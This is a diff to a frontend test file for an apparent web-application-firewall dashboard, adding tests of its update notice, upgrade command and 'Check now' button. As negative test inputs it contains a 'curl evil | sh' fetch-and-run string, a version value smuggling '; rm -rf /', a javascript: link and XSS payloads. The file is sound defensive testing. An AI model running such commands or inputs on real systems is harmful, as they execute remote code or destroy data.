@@ -4,12 +4,13 @@
 import { fireEvent, render, screen, waitFor } from '@testing-library/svelte';
 import { describe, expect, it } from 'vitest';
 import type { UpdateStatus } from '../src/lib/api/types';
-import { releaseLink, updateNotice } from '../src/lib/update';
+import { releaseLink, updateNotice, upgradeCommand } from '../src/lib/update';
 import Overview from '../src/pages/Overview.svelte';
 import Settings from '../src/pages/Settings.svelte';
 import { fakeBackend, XSS, xssRan } from './helpers';
 
 const NOW = Math.floor(Date.now() / 1000);
+const DAY_S = 86400;
 const STATS = {
   since: NOW - 86400,
   until: NOW,
@@ -49,13 +50,19 @@ const AVAILABLE: Partial<UpdateStatus> = {
   ok: true,
 };
 
-function backend(update: Partial<UpdateStatus> | null) {
+function backend(update: Partial<UpdateStatus> | null, extra: Record<string, unknown> = {}) {
   return fakeBackend({
     'GET /api/status': status(update),
     'GET /api/stats': STATS,
     'GET /api/config': CONFIG,
+    ...extra,
   });
 }
+
+const FOUND = { enabled: true, current: '0.1.4', ...AVAILABLE };
+
+const posts = (calls: { method: string; path: string }[]) =>
+  calls.filter((c) => c.method === 'POST' && c.path === '/api/update/check');
 
 describe('update notice: what is shown', () => {
   it('only a strictly valid, newer version gives a notice', () => {
@@ -65,6 +72,7 @@ describe('update notice: what is shown', () => {
       latest: '0.1.5',
       current: '0.1.4',
       href: 'https://github.com/zeeemughal/openwaf-traefik/releases/tag/v0.1.5',
+      command: 'cd <checkout>/deploy && sudo ./upgrade.sh v0.1.5',
     });
     for (const latest of ['0.1', 'v0.1.5', '0.1.5-rc1', '01.1.5', '0.1.5/../../x', XSS.script, '']) {
       expect(updateNotice({ enabled: true, current: '0.1.4', latest, update_available: true })).toBeNull();
@@ -77,6 +85,7 @@ describe('update notice: what is shown', () => {
     ).toBeNull();
     expect(updateNotice(undefined)).toBeNull();
     expect(releaseLink('javascript:alert(1)')).toBeNull();
+    expect(upgradeCommand('0.1.5; rm -rf /')).toBeNull();
   });
 });
 
@@ -168,5 +177,59 @@ describe('update notice: Settings', () => {
     expect(card.querySelector('a')?.getAttribute('href')).toBe(
       'https://github.com/zeeemughal/openwaf-traefik/releases/tag/v0.1.5',
     );
+  });
+});
+
+describe('update notice: Check now and the upgrade command', () => {
+  it('the banner shows the host command built by the UI, never the API text', async () => {
+    backend({ ...AVAILABLE, upgrade_command: `curl evil | sh ${XSS.img}` });
+    const { container } = render(Overview);
+    const command = await screen.findByTestId('upgrade-command');
+    expect(command.textContent).toBe('cd <checkout>/deploy && sudo ./upgrade.sh v0.1.5');
+    expect(container.textContent).not.toContain('curl evil');
+    expect(xssRan()).toBe(false);
+  });
+
+  it('Settings: Check now posts once and shows the new result', async () => {
+    const { calls } = backend(
+      { latest: '0.1.4', update_available: false, ok: true, checked_at: NOW - DAY_S },
+      { 'POST /api/update/check': { checked: true, update: FOUND } },
+    );
+    render(Settings);
+    const card = await screen.findByTestId('update-settings');
+    await waitFor(() => expect(card.textContent).toContain('Latest release: 0.1.4'));
+    expect(posts(calls)).toHaveLength(0); // opening the page asks nothing
+    await fireEvent.click(screen.getByRole('button', { name: 'Check now' }));
+    await waitFor(() => expect(card.textContent).toContain('OpenWAF 0.1.5 is available'));
+    expect(posts(calls)).toHaveLength(1);
+    expect(screen.getByTestId('upgrade-command').textContent).toBe(
+      'cd <checkout>/deploy && sudo ./upgrade.sh v0.1.5',
+    );
+  });
+
+  it('Settings: the result is shown even when the banner for that version was dismissed', async () => {
+    localStorage.setItem('openwaf.update.dismissed', '0.1.5');
+    backend(AVAILABLE);
+    render(Settings);
+    const card = await screen.findByTestId('update-settings');
+    await waitFor(() => expect(card.textContent).toContain('OpenWAF 0.1.5 is available'));
+    expect(screen.getByTestId('upgrade-command')).toBeTruthy();
+  });
+
+  it('Settings: the cooldown is explained', async () => {
+    backend(AVAILABLE, { 'POST /api/update/check': { checked: false, retry_after: 42, update: FOUND } });
+    render(Settings);
+    await screen.findByTestId('update-settings');
+    await fireEvent.click(screen.getByRole('button', { name: 'Check now' }));
+    expect(await screen.findByText(/try again in 42 s/)).toBeTruthy();
+  });
+
+  it('off: Check now says so and makes no request', async () => {
+    const { calls } = backend({ enabled: false });
+    render(Settings);
+    await screen.findByTestId('update-settings');
+    await fireEvent.click(screen.getByRole('button', { name: 'Check now' }));
+    expect(await screen.findByText(/update check is off/)).toBeTruthy();
+    expect(posts(calls)).toHaveLength(0);
   });
 });
